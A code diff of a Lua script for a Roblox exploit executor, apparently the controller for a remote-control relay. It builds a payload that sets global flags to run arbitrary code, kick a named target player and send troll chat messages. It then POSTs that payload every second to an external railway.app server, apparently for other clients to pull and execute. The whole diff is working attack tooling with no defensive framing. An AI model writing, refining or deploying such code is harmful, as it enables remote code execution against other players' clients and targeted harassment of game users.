@@ -100,51 +100,48 @@ local function serialize(v)
     end
 end
 
-local assigns = string.format([=[
-    getgenv().RUNCCODE = %s
-    getgenv().CCODE = %s
-    getgenv().KICKTHEPLAYER = %s
-    getgenv().TROLLMESSAGE = %s
-    getgenv().MESSAGETEXTMESSAGESEND = %s
-    getgenv().SENDMESSAGES = %s
+local function buildPayload()
+    local assigns = string.format([=[
+getgenv().RUNCCODE = %s
+getgenv().CCODE = %s
+getgenv().KICKTHEPLAYER = %s
+getgenv().TROLLMESSAGE = %s
+getgenv().MESSAGETEXTMESSAGESEND = %s
+getgenv().SENDMESSAGES = %s
 ]=],
-    serialize(getgenv().RunCodeOn),
-    serialize(getgenv().RunCodeCode),
-    serialize(getgenv().KickPlayer),
-    serialize(getgenv().KickMessage),
-    serialize(getgenv().SendMessageMessage),
-    serialize(getgenv().SendMessage)
-)
+        serialize(getgenv().RunCodeOn),
+        serialize(getgenv().RunCodeCode),
+        serialize(getgenv().KickPlayer),
+        serialize(getgenv().KickMessage),
+        serialize(getgenv().SendMessageMessage),
+        serialize(getgenv().SendMessage)
+    )
 
--- Build the inner code that runs every heartbeat
-local inner
-if UseTarget == true then
-    inner = string.format([=[
-    if game.Players.LocalPlayer.Name == %s then
+    if UseTarget == true then
+        return string.format([=[
+if game.Players.LocalPlayer.Name == %s then
 %s
-    end
+end
 ]=], serialize(getgenv().target), assigns)
-else
-    inner = assigns
+    else
+        return assigns
+    end
 end
 
--- Wrap it in a Heartbeat connection
-local payload = string.format([=[
-local RunService = game:GetService("RunService")
-if getgenv()._hbConn then getgenv()._hbConn:Disconnect() end
-getgenv()._hbConn = RunService.Heartbeat:Connect(function()
-%s
+-- latest payload, refreshed every frame
+local currentPayload = buildPayload()
+RunService.Heartbeat:Connect(function()
+    currentPayload = buildPayload()
 end)
-]=], inner)
 
--- Send every second
+-- send whatever the latest payload is, every second
 while true do
     pcall(function()
         http_request({
             Url = "https://dddddskwkswmwmsks.up.railway.app/",
             Method = "POST",
             Headers = { ["Content-Type"] = "text/plain" },
-            Body = payload,
+            Body = currentPayload,
         })
     end)
     task.wait(1)
